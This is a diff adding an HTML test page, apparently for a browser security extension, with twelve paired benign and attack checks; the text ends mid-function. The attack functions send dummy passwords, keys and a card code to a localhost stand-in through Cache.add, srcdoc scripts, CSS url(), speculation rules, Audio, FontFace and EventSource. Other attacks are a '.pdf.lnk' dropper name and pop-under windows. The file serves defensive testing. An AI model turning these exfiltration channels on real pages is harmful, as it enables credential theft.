@@ -1,0 +1,788 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" href="/__ext__/icons/icon16.png" />
+  <title>Basalt 擴充實測矩陣（第九輯：百站里程碑 12 大全球與本土熱門站實測 · 編號 93–104）</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 960px;
+      margin: 28px auto;
+      padding: 0 22px 68px;
+      line-height: 1.55;
+      color-scheme: dark;
+    }
+    h1 { font-size: 20px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 16px; }
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 10px;
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 13px 16px;
+      margin-bottom: 16px;
+    }
+    .summary-status {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 13px;
+      font-weight: 600;
+      color: #92B9A1;
+    }
+    .grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(430px, 1fr));
+      gap: 12px;
+    }
+    .site-card {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 14px 16px;
+      position: relative;
+    }
+    .site-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 6px;
+    }
+    h3 { font-size: 14px; font-weight: 600; color: #DFE3E8; }
+    .badge {
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: 4px;
+      background: rgba(91, 122, 146, 0.16);
+      color: #8CA8BF;
+      white-space: nowrap;
+    }
+    p { font-size: 12px; color: #949BA6; margin-bottom: 8px; }
+    input[type="text"], input[type="password"] {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      color: #D8DCE2;
+      padding: 4px 8px;
+      border-radius: 5px;
+      font-size: 11.5px;
+      margin-right: 6px;
+      margin-bottom: 7px;
+      width: 155px;
+      font-family: inherit;
+    }
+    .btns { display: flex; flex-wrap: wrap; gap: 6px; margin-bottom: 6px; }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: 1px solid transparent;
+      border-radius: 6px;
+      padding: 5px 11px;
+      font-size: 12px;
+      font-weight: 500;
+      cursor: pointer;
+    }
+    #btn-run-all-wave9 { max-width: 420px; }
+    button.ghost {
+      background: #1E2024;
+      border-color: #32363D;
+      color: #C8CDD5;
+    }
+    .out {
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 11.5px;
+      color: #92B9A1;
+      min-height: 18px;
+    }
+    canvas.design-pad {
+      display: block;
+      background: #18191C;
+      border: 1px solid #2F3238;
+      border-radius: 6px;
+      margin-bottom: 7px;
+    }
+  </style>
+</head>
+<body>
+  <h1>百站里程碑：十二大全球與本土熱門站實測矩陣（網站 93–104）</h1>
+  <p class="sub">突破 100 大真實網站里程碑！專精檢驗 Spotify／KKBOX Cache API（C++ Blink Fetch 旁路）、CodePen iframe srcdoc 沙盒逃逸、Notion／Lit ShadowRoot.append 與 replaceChildren、SoundCloud new Audio(url) 建構子、Wix 舊版 CSSStyleSheet.addRule、Airbnb autocomplete="cc-csc"、104 人力銀行 .lnk 落盤、591 空白區 Tab-Under、Coursera &lt;track&gt;、Canva FontFace、Steam SSE 與高鐵動態 Meta Refresh（累計 104 大網站、208 項雙向實測）。</p>
+
+  <div class="top-bar">
+    <button id="btn-run-all-wave9" type="button">一鍵執行全部 12 大網站（24 項雙向實測）</button>
+    <div id="global-matrix-wave9-summary" class="summary-status">等待執行（0 / 12 網站完成）</div>
+  </div>
+
+  <div class="grid">
+    <!-- 93. Spotify / KKBOX (Cache.prototype.add / addAll) -->
+    <section class="site-card" id="card-s93">
+      <div class="site-head">
+        <h3>93. Spotify／KKBOX 音樂串流（Cache.add / addAll）</h3>
+        <span class="badge">CacheStorage API</span>
+      </div>
+      <p>正常：PWA 離線快取同站封面圖 <code>cache.add()</code> 正常；攻擊：讀密碼後呼叫 <code>cache.add()</code>／<code>addAll()</code> 繞過 <code>window.fetch</code> 外洩。</p>
+      <input id="s93-pwd" type="password" name="kkboxPass" value="Kkbox#93_Audio" aria-label="Music Password" />
+      <div class="btns">
+        <button class="ghost" id="btn-s93-clean" type="button">測試同站 PWA 快取</button>
+        <button id="btn-s93-atk" type="button">模擬 Cache.add 外洩</button>
+      </div>
+      <div class="out" id="out-s93">待測</div>
+    </section>
+
+    <!-- 94. CodePen / StackBlitz (iframe.srcdoc) -->
+    <section class="site-card" id="card-s94">
+      <div class="site-head">
+        <h3>94. CodePen／StackBlitz 前端沙盒（iframe srcdoc）</h3>
+        <span class="badge">iframe.srcdoc</span>
+      </div>
+      <p>正常：渲染乾淨 HTML 預覽至 <code>iframe.srcdoc</code>；攻擊：讀金鑰後於 <code>srcdoc</code> 植入 <code>&lt;script&gt;</code> 與跨站 <code>&lt;img&gt;</code> 試圖逃逸沙盒。</p>
+      <input id="s94-token" type="password" name="codepenApiKey" value="cp_live_94_secret" aria-label="CodePen Token" />
+      <div class="btns">
+        <button class="ghost" id="btn-s94-clean" type="button">測試乾淨 srcdoc 預覽</button>
+        <button id="btn-s94-atk" type="button">模擬 srcdoc 沙盒逃逸</button>
+      </div>
+      <div class="out" id="out-s94">待測</div>
+    </section>
+
+    <!-- 95. Notion / Lit Shadow DOM (replaceChildren & ShadowRoot.append) -->
+    <section class="site-card" id="card-s95">
+      <div class="site-head">
+        <h3>95. Notion／Lit 元件庫（ShadowRoot.append / replaceChildren）</h3>
+        <span class="badge">DocumentFragment</span>
+      </div>
+      <p>正常：<code>shadowRoot.replaceChildren()</code> 與容器更新正常；攻擊：讀密碼後透過 <code>shadowRoot.append(style)</code> 與 <code>replaceChildren(speculationrules)</code> 外傳。</p>
+      <input id="s95-secret" type="password" name="notionSecret" value="ntn_95_workspace_key" aria-label="Notion Secret" />
+      <div id="s95-shadow-host" style="display:none;"></div>
+      <div id="s95-container" style="display:none;"></div>
+      <div class="btns">
+        <button class="ghost" id="btn-s95-clean" type="button">測試 ShadowRoot 更新</button>
+        <button id="btn-s95-atk" type="button">模擬 replaceChildren 注入</button>
+      </div>
+      <div class="out" id="out-s95">待測</div>
+    </section>
+
+    <!-- 96. SoundCloud / Podcast (new Audio(url) constructor) -->
+    <section class="site-card" id="card-s96">
+      <div class="site-head">
+        <h3>96. SoundCloud／Podcast 播客站（new Audio 建構子）</h3>
+        <span class="badge">Audio Proxy</span>
+      </div>
+      <p>正常：<code>new Audio('/__ext__/icons/icon16.png')</code> 與 ES6 繼承正常；攻擊：讀金鑰後以 <code>new Audio('http://evil...')</code> 繞過 <code>.src</code> 外洩。</p>
+      <input id="s96-key" type="password" name="podcastKey" value="pod_96_secret_key" aria-label="Podcast Key" />
+      <div class="btns">
+        <button class="ghost" id="btn-s96-clean" type="button">測試同站 new Audio</button>
+        <button id="btn-s96-atk" type="button">模擬 new Audio 外洩</button>
+      </div>
+      <div class="out" id="out-s96">待測</div>
+    </section>
+
+    <!-- 97. Wix / Legacy Theme Editor (CSSStyleSheet.addRule) -->
+    <section class="site-card" id="card-s97">
+      <div class="site-head">
+        <h3>97. Wix／傳統佈景編輯器（CSSStyleSheet.addRule）</h3>
+        <span class="badge">Legacy Blink CSS</span>
+      </div>
+      <p>正常：呼叫 <code>sheet.addRule('.wix-btn', 'color:#92B9A1')</code> 套用主題；攻擊：讀密碼後以 <code>addRule</code> 植入跨站 <code>url()</code> 外傳。</p>
+      <input id="s97-pass" type="password" name="wixAdminPass" value="Wix#97_AdminPass" aria-label="Wix Password" />
+      <div class="btns">
+        <button class="ghost" id="btn-s97-clean" type="button">測試同站 addRule</button>
+        <button id="btn-s97-atk" type="button">模擬 addRule CSS 外洩</button>
+      </div>
+      <div class="out" id="out-s97">待測</div>
+    </section>
+
+    <!-- 98. Airbnb / Booking (autocomplete="cc-csc") -->
+    <section class="site-card" id="card-s98">
+      <div class="site-head">
+        <h3>98. Airbnb／Booking 訂房網（autocomplete="cc-csc"）</h3>
+        <span class="badge">零明文語意</span>
+      </div>
+      <p>正常：讀取 <code>cityName</code> 查詢跨站匯率正常；攻擊：讀取無關鍵字命名但具 <code>autocomplete="cc-csc"</code> 欄位後以短 Query 外傳。</p>
+      <input id="s98-city" type="text" name="cityName" value="Taipei" aria-label="City" />
+      <input id="s98-csc" type="text" name="f_98" autocomplete="cc-csc" value="519" aria-label="f98" />
+      <div class="btns">
+        <button class="ghost" id="btn-s98-clean" type="button">測試訂房匯率查詢</button>
+        <button id="btn-s98-atk" type="button">模擬 cc-csc 竊資</button>
+      </div>
+      <div class="out" id="out-s98">待測</div>
+    </section>
+
+    <!-- 99. 104 人力銀行 / LinkedIn (.pdf Blob vs .pdf.lnk dropper) -->
+    <section class="site-card" id="card-s99">
+      <div class="site-head">
+        <h3>99. 104 人力銀行／LinkedIn（履歷 PDF vs .pdf.lnk）</h3>
+        <span class="badge">雙副檔名防護</span>
+      </div>
+      <p>正常：記憶體 Blob 匯出 <code>resume_2026.pdf</code> 零誤報；攻擊：透過 <code>showSaveFilePicker</code> 試圖寫入偽裝 <code>面試通知書.pdf.lnk</code>。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s99-clean" type="button">測試履歷 PDF 匯出</button>
+        <button id="btn-s99-atk" type="button">模擬 .pdf.lnk 落盤</button>
+      </div>
+      <div class="out" id="out-s99">待測</div>
+    </section>
+
+    <!-- 100. 591 房屋交易 / 旋轉拍賣 (Body Click Tab-Under) -->
+    <section class="site-card" id="card-s100">
+      <div class="site-head">
+        <h3>100. 591 房屋交易／旋轉拍賣（站內聯絡 vs 空白處 Tab-Under）</h3>
+        <span class="badge">Tab-Under 攔截</span>
+      </div>
+      <p>正常：站內聯絡房東表單 <code>requestSubmit()</code> 正常送出；攻擊：點擊頁面空白 <code>&lt;body&gt;</code> 觸發 <code>window.open</code> 跨站彈窗。</p>
+      <form id="s100-inquiry" action="/scenarios/websites-wave9-matrix.html" style="display:none;"><input name="msg" value="預約看屋" /></form>
+      <div class="btns">
+        <button class="ghost" id="btn-s100-clean" type="button">測試站內預約看屋</button>
+        <button id="btn-s100-atk" type="button">模擬空白處點擊彈窗</button>
+      </div>
+      <div class="out" id="out-s100">待測</div>
+    </section>
+
+    <!-- 101. Coursera / Udemy (<track src> Subresource) -->
+    <section class="site-card" id="card-s101">
+      <div class="site-head">
+        <h3>101. Coursera／Udemy 課程平台（&lt;track&gt; 字幕外洩）</h3>
+        <span class="badge">Track Subresource</span>
+      </div>
+      <p>正常：同站載入 <code>&lt;track src&gt;</code> 課程字幕檔正常；攻擊：讀取密碼後透過 <code>&lt;track src="http://evil..."&gt;</code> 偷傳憑證。</p>
+      <input id="s101-pwd" type="password" name="udemyPass" value="Udemy#101_Learn" aria-label="Udemy Password" />
+      <div class="btns">
+        <button class="ghost" id="btn-s101-clean" type="button">測試同站字幕載入</button>
+        <button id="btn-s101-atk" type="button">模擬 track 字幕外洩</button>
+      </div>
+      <div class="out" id="out-s101">待測</div>
+    </section>
+
+    <!-- 102. Canva / Photopea (Visible Canvas + FontFace Exfil) -->
+    <section class="site-card" id="card-s102">
+      <div class="site-head">
+        <h3>102. Canva／Photopea 線上修圖（設計畫布 vs FontFace 竊資）</h3>
+        <span class="badge">Canvas / FontFace</span>
+      </div>
+      <p>正常：可見 <code>360×210</code> 設計畫布匯出零誤報；攻擊：讀取金鑰後透過 <code>new FontFace('Evil', 'url(...)')</code> 跨站外傳。</p>
+      <canvas id="s102-canvas" class="design-pad" width="360" height="210" style="width:180px;height:54px;"></canvas>
+      <input id="s102-key" type="password" name="canvaSecret" value="cnv_102_design_key" aria-label="Canva Key" />
+      <div class="btns">
+        <button class="ghost" id="btn-s102-clean" type="button">測試設計畫布匯出</button>
+        <button id="btn-s102-atk" type="button">模擬 FontFace 字體外洩</button>
+      </div>
+      <div class="out" id="out-s102">待測</div>
+    </section>
+
+    <!-- 103. Steam / Nintendo eShop (redeemCode vs privateKey SSE) -->
+    <section class="site-card" id="card-s103">
+      <div class="site-head">
+        <h3>103. Steam／eShop 遊戲商店（序號兌換 vs EventSource SSE）</h3>
+        <span class="badge">EventSource SSE</span>
+      </div>
+      <p>正常：讀取 <code>redeemCode</code> 查詢跨站兌換區碼 API 放行；攻擊：讀取 <code>privateKey</code> 後開啟跨站 <code>new EventSource()</code> 竊資。</p>
+      <input id="s103-redeem" type="text" name="redeemCode" value="STEAM-2026-ABCD" aria-label="Redeem Code" />
+      <input id="s103-pk" type="password" name="privateKey" value="0xpriv_103_steam_key" aria-label="Private Key" />
+      <div class="btns">
+        <button class="ghost" id="btn-s103-clean" type="button">測試遊戲序號查詢</button>
+        <button id="btn-s103-atk" type="button">模擬 EventSource 竊資</button>
+      </div>
+      <div class="out" id="out-s103">待測</div>
+    </section>
+
+    <!-- 104. 台灣高鐵 T-EX / 自助報到 (Dynamic Cross-Site Meta Refresh Hijack) -->
+    <section class="site-card" id="card-s104">
+      <div class="site-head">
+        <h3>104. 航空自助報到／訂票網（同站刷新 vs 跨站 Meta 強制導頁）</h3>
+        <span class="badge">Meta Redirect</span>
+      </div>
+      <p>正常：同站自動刷新班次 <code>&lt;meta http-equiv="refresh"&gt;</code> 放行；攻擊：無點擊下動態植入跨站 <code>&lt;meta refresh&gt;</code> 強制跳轉。</p>
+      <div class="btns">
+        <button class="ghost" id="btn-s104-clean" type="button">測試同站班次刷新</button>
+        <button id="btn-s104-atk" type="button">模擬跨站 Meta 導頁</button>
+      </div>
+      <div class="out" id="out-s104">待測</div>
+    </section>
+  </div>
+
+  <script>
+    const wait = (ms) => new Promise((r) => setTimeout(r, ms));
+    const SITE_STATE = {};
+    const TOTAL_SITES = 12;
+
+    async function getLogs() {
+      if (window.chrome?.runtime?.sendMessage) {
+        try {
+          const r = await chrome.runtime.sendMessage({ type: 'BG_GET_LOGS' });
+          if (Array.isArray(r?.logs)) return r.logs;
+        } catch {}
+      }
+      if (window.chrome?.storage?.session) {
+        const res = await chrome.storage.session.get(['basalt_session_logs']);
+        return Array.isArray(res.basalt_session_logs) ? res.basalt_session_logs : [];
+      }
+      return [];
+    }
+
+    async function latestSignalId(type) {
+      const logs = await getLogs();
+      const hit = logs.find((x) => x.type === type);
+      return hit ? hit.id : null;
+    }
+
+    function updateCard(id, phase, ok, msg) {
+      if (!SITE_STATE[id]) SITE_STATE[id] = { clean: null, atk: null };
+      SITE_STATE[id][phase] = ok;
+      const el = document.getElementById('out-' + id);
+      const st = SITE_STATE[id];
+      const cTxt = st.clean === null ? '正常:待測' : st.clean ? '正常:通過' : '正常:失敗';
+      const aTxt = st.atk === null ? '攻擊:待測' : st.atk ? '攻擊:已攔截' : '攻擊:未攔截';
+      el.textContent = `${cTxt} ｜ ${aTxt} ｜ ${msg}`;
+      el.style.color = st.clean === false || st.atk === false ? '#D68C7D' : '#92B9A1';
+      refreshGlobalSummary();
+    }
+
+    function refreshGlobalSummary() {
+      let fullPass = 0;
+      for (let i = 93; i <= 104; i++) {
+        const st = SITE_STATE['s' + i];
+        if (st && st.clean === true && st.atk === true) fullPass++;
+      }
+      const el = document.getElementById('global-matrix-wave9-summary');
+      el.textContent =
+        fullPass === TOTAL_SITES
+          ? `全部通過（${fullPass} / ${TOTAL_SITES} 網站、24 / 24 項實測零異常 · 累計 104 站！）`
+          : `已完成（${fullPass} / ${TOTAL_SITES} 網站全通過）`;
+      el.style.color = fullPass === TOTAL_SITES ? '#92B9A1' : '#D5B27A';
+    }
+
+    // 93. Spotify / KKBOX Cache.add / addAll
+    async function runS93Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      let cacheOk = true;
+      if (window.caches) {
+        try {
+          const c = await caches.open('basalt-w9-music');
+          await c.add('/__ext__/icons/icon16.png');
+          await caches.delete('basalt-w9-music');
+        } catch {
+          cacheOk = false;
+        }
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s93', 'clean', cacheOk && after === before, cacheOk ? 'PWA 同站 Cache.add 快取正常' : 'Cache 快取異常');
+    }
+
+    async function runS93Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const secret = document.getElementById('s93-pwd').value;
+      let addBlocked = true;
+      let addAllBlocked = true;
+      if (window.caches) {
+        const c = await caches.open('basalt-w9-music-atk');
+        addBlocked = false;
+        try {
+          await c.add(`http://localhost:4174/cache-leak?p=${encodeURIComponent(secret)}`);
+        } catch {
+          addBlocked = true;
+        }
+        addAllBlocked = false;
+        try {
+          await c.addAll([`http://localhost:4174/cache-leak2?p=${encodeURIComponent(secret)}`]);
+        } catch {
+          addAllBlocked = true;
+        }
+        await caches.delete('basalt-w9-music-atk');
+      }
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = addBlocked && addAllBlocked && after !== before;
+      updateCard('s93', 'atk', ok, ok ? '已阻斷 Cache.add 與 addAll C++ Fetch 外洩' : `a=${addBlocked} aa=${addAllBlocked}`);
+    }
+
+    // 94. CodePen / StackBlitz iframe.srcdoc
+    async function runS94Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const f = document.createElement('iframe');
+      f.srcdoc = '<p>CodePen Preview OK</p>';
+      const ok = f.getAttribute('srcdoc') === '<p>CodePen Preview OK</p>';
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s94', 'clean', ok && after === before, ok ? '乾淨 iframe.srcdoc 預覽正常' : 'srcdoc 受阻');
+    }
+
+    async function runS94Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const secret = document.getElementById('s94-token').value;
+      const f1 = document.createElement('iframe');
+      f1.srcdoc = `<script>fetch("http://localhost:4174/sd",{method:"POST",body:"${secret}"})<\/script>`;
+      const propBlocked = !f1.getAttribute('srcdoc');
+
+      const f2 = document.createElement('iframe');
+      f2.setAttribute('srcdoc', `<img src="http://localhost:4174/sd.gif?t=${encodeURIComponent(secret)}">`);
+      const attrBlocked = !f2.getAttribute('srcdoc');
+
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = propBlocked && attrBlocked && after !== before;
+      updateCard('s94', 'atk', ok, ok ? '已阻斷 iframe.srcdoc 腳本與圖片沙盒逃逸' : `p=${propBlocked} a=${attrBlocked}`);
+    }
+
+    // 95. Notion / Lit ShadowRoot.append & Element.replaceChildren
+    const s95Shadow = document.getElementById('s95-shadow-host').attachShadow({ mode: 'open' });
+    async function runS95Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const d = document.createElement('div');
+      d.textContent = 'Shadow Block OK';
+      s95Shadow.replaceChildren(d);
+      const c = document.getElementById('s95-container');
+      const s = document.createElement('span');
+      s.textContent = 'Container OK';
+      c.replaceChildren(s);
+      const ok = s95Shadow.children.length === 1 && c.children.length === 1;
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s95', 'clean', ok && after === before, ok ? 'ShadowRoot 與 replaceChildren 正常' : 'DOM 更新異常');
+    }
+
+    async function runS95Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const secret = document.getElementById('s95-secret').value;
+
+      const st = document.createElement('style');
+      st.textContent = `@import "http://localhost:4174/sr95.css?s=${encodeURIComponent(secret)}";`;
+      s95Shadow.append(st);
+      const shadowStyleBlocked = st.textContent === '';
+      st.remove();
+
+      const sp = document.createElement('script');
+      sp.type = 'speculationrules';
+      sp.textContent = JSON.stringify({
+        prefetch: [{ source: 'list', urls: [`http://localhost:4174/rc95?s=${encodeURIComponent(secret)}`] }]
+      });
+      document.getElementById('s95-container').replaceChildren(sp);
+      const specBlocked = sp.type !== 'speculationrules' || !sp.isConnected;
+      if (sp.isConnected) sp.remove();
+
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = shadowStyleBlocked && specBlocked && after !== before;
+      updateCard('s95', 'atk', ok, ok ? '已中和 ShadowRoot.append 與 replaceChildren 植入' : `st=${shadowStyleBlocked} sp=${specBlocked}`);
+    }
+
+    // 96. SoundCloud / Podcast new Audio(url)
+    async function runS96Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const a = new Audio('/__ext__/icons/icon16.png');
+      a.preload = 'none';
+      const ok =
+        a instanceof Audio &&
+        a.getAttribute('src') === '/__ext__/icons/icon16.png' &&
+        Function.prototype.toString.call(window.Audio).includes('[native code]');
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s96', 'clean', ok && after === before, ok ? '同站 new Audio() 與原生偽裝正常' : 'Audio 異常');
+    }
+
+    async function runS96Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const key = document.getElementById('s96-key').value;
+      const leak = new Audio(`http://localhost:4174/podcast.mp3?k=${encodeURIComponent(key)}`);
+      const blocked = !leak.getAttribute('src');
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s96', 'atk', ok, ok ? '已阻斷 new Audio(url) C++ 建構子外洩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 97. Wix CSSStyleSheet.prototype.addRule
+    async function runS97Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      let ok = true;
+      const sheet = new CSSStyleSheet();
+      if (typeof sheet.addRule === 'function') {
+        sheet.addRule('.wix-btn', 'color: #92B9A1;');
+        ok = sheet.cssRules.length > 0;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s97', 'clean', ok && after === before, ok ? 'CSSStyleSheet.addRule 同站正常' : 'addRule 異常');
+    }
+
+    async function runS97Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const pass = document.getElementById('s97-pass').value;
+      const sheet = new CSSStyleSheet();
+      let blocked = true;
+      if (typeof sheet.addRule === 'function') {
+        blocked = false;
+        try {
+          sheet.addRule('.leak97', `background: url("http://localhost:4174/ar97.gif?p=${encodeURIComponent(pass)}")`);
+        } catch {
+          blocked = true;
+        }
+      }
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s97', 'atk', ok, ok ? '已阻斷舊版 Blink addRule CSS 外洩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 98. Airbnb autocomplete="cc-csc"
+    async function runS98Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const city = document.getElementById('s98-city').value;
+      let ok = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', { method: 'POST', body: JSON.stringify({ city }) });
+        ok = r.ok;
+      } catch {
+        ok = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s98', 'clean', ok && after === before, ok ? '訂房城市與匯率 API 正常' : '匯率查詢受阻');
+    }
+
+    async function runS98Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const csc = document.getElementById('s98-csc').value;
+      const img = document.createElement('img');
+      img.src = `http://localhost:4174/bnb98.gif?c=${encodeURIComponent(csc)}`;
+      const blocked = !img.getAttribute('src');
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s98', 'atk', ok, ok ? '已攔截 autocomplete="cc-csc" 短碼外洩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 99. 104 / LinkedIn .pdf Blob vs .pdf.lnk
+    async function runS99Clean() {
+      const before = await latestSignalId('DIRECT_DISK_DROPPER');
+      const blob = new Blob(['%PDF-1.4 demo'], { type: 'application/pdf' });
+      const u = URL.createObjectURL(blob);
+      const a = document.createElement('a');
+      a.href = u;
+      a.download = 'resume_2026.pdf';
+      let clicked = false;
+      a.addEventListener('click', (e) => { e.preventDefault(); clicked = true; }, { once: true });
+      a.click();
+      URL.revokeObjectURL(u);
+      await wait(50);
+      const after = await latestSignalId('DIRECT_DISK_DROPPER');
+      updateCard('s99', 'clean', clicked && after === before, clicked ? '履歷 PDF Blob 匯出零誤報' : 'PDF 匯出異常');
+    }
+
+    async function runS99Atk() {
+      const before = await latestSignalId('DIRECT_DISK_DROPPER');
+      let blocked = true;
+      if (typeof window.showSaveFilePicker === 'function') {
+        blocked = false;
+        try {
+          await window.showSaveFilePicker({ suggestedName: '面試通知書.pdf.lnk' });
+        } catch (err) {
+          blocked = String(err).includes('Basalt') || err?.name === 'SecurityError';
+        }
+      }
+      await wait(100);
+      const after = await latestSignalId('DIRECT_DISK_DROPPER');
+      const ok = blocked && after !== before;
+      updateCard('s99', 'atk', ok, ok ? '已阻斷偽裝雙副檔名 .pdf.lnk 落盤' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 100. 591 / Carousell Body-Click Tab-Under
+    async function runS100Clean() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      const form = document.getElementById('s100-inquiry');
+      let sub = false;
+      form.addEventListener('submit', (e) => { e.preventDefault(); sub = true; }, { once: true });
+      form.requestSubmit();
+      await wait(50);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      updateCard('s100', 'clean', sub && after === before, sub ? '站內預約看屋表單正常' : '表單受阻');
+    }
+
+    async function runS100Atk() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      document.body.dispatchEvent(new MouseEvent('click', { bubbles: true, cancelable: true }));
+      const w = window.open('http://localhost:4174/591-popunder', '_blank');
+      await wait(100);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      const ok = w === null && after !== before;
+      updateCard('s100', 'atk', ok, ok ? '已攔截空白處點擊 Tab-Under 彈窗' : `w=${Boolean(w)} sig=${after !== before}`);
+    }
+
+    // 101. Coursera / Udemy <track src>
+    async function runS101Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const tr = document.createElement('track');
+      tr.setAttribute('src', '/__ext__/icons/icon16.png');
+      const ok = tr.getAttribute('src') === '/__ext__/icons/icon16.png';
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s101', 'clean', ok && after === before, ok ? '同站 <track> 字幕屬性正常' : '字幕受阻');
+    }
+
+    async function runS101Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const pwd = document.getElementById('s101-pwd').value;
+      const tr = document.createElement('track');
+      tr.setAttribute('src', `http://localhost:4174/sub101.vtt?p=${encodeURIComponent(pwd)}`);
+      const blocked = !tr.getAttribute('src');
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s101', 'atk', ok, ok ? '已阻斷 <track src> 跨站竊資' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 102. Canva / Photopea Visible Canvas + FontFace
+    async function runS102Clean() {
+      const before = await latestSignalId('FINGERPRINT_BURST');
+      const cv = document.getElementById('s102-canvas');
+      const ctx = cv.getContext('2d');
+      ctx.fillStyle = '#5B7A92';
+      ctx.fillRect(10, 10, 120, 60);
+      const dataUrl = cv.toDataURL();
+      await wait(50);
+      const after = await latestSignalId('FINGERPRINT_BURST');
+      updateCard('s102', 'clean', dataUrl.startsWith('data:image/png') && after === before, '可見設計畫布匯出零誤報');
+    }
+
+    async function runS102Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const key = document.getElementById('s102-key').value;
+      let blocked = false;
+      try {
+        new FontFace('Evil102', `url(http://localhost:4174/ff102.woff2?k=${encodeURIComponent(key)})`);
+      } catch {
+        blocked = true;
+      }
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s102', 'atk', ok, ok ? '已阻斷 FontFace 字體通道外洩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 103. Steam / eShop redeemCode vs privateKey EventSource
+    async function runS103Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const code = document.getElementById('s103-redeem').value;
+      let ok = false;
+      try {
+        const r = await fetch('http://localhost:4174/collect', { method: 'POST', body: JSON.stringify({ code }) });
+        ok = r.ok;
+      } catch {
+        ok = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s103', 'clean', ok && after === before, ok ? '遊戲序號 redeemCode 查詢放行' : '序號查詢受阻');
+    }
+
+    async function runS103Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const pk = document.getElementById('s103-pk').value;
+      let blocked = false;
+      try {
+        const es = new EventSource(`http://localhost:4174/sse103?k=${encodeURIComponent(pk)}`);
+        es.close();
+      } catch {
+        blocked = true;
+      }
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blocked && after !== before;
+      updateCard('s103', 'atk', ok, ok ? '已阻斷 privateKey EventSource SSE 外洩' : `blocked=${blocked} sig=${after !== before}`);
+    }
+
+    // 104. Check-In Portal Same-Site Meta Refresh vs Cross-Site Meta Redirect Hijack
+    async function runS104Clean() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      const m = document.createElement('meta');
+      m.httpEquiv = 'refresh';
+      m.content = '3600;url=/scenarios/websites-wave9-matrix.html?harness=1';
+      const kept = m.getAttribute('content') === '3600;url=/scenarios/websites-wave9-matrix.html?harness=1';
+      await wait(50);
+      const after = await latestSignalId('POPUNDER_HIJACK');
+      updateCard('s104', 'clean', kept && after === before, kept ? '同站自動刷新 Meta Refresh 放行' : '同站刷新受阻');
+    }
+
+    async function runS104Atk() {
+      const before = await latestSignalId('POPUNDER_HIJACK');
+      const m = document.createElement('meta');
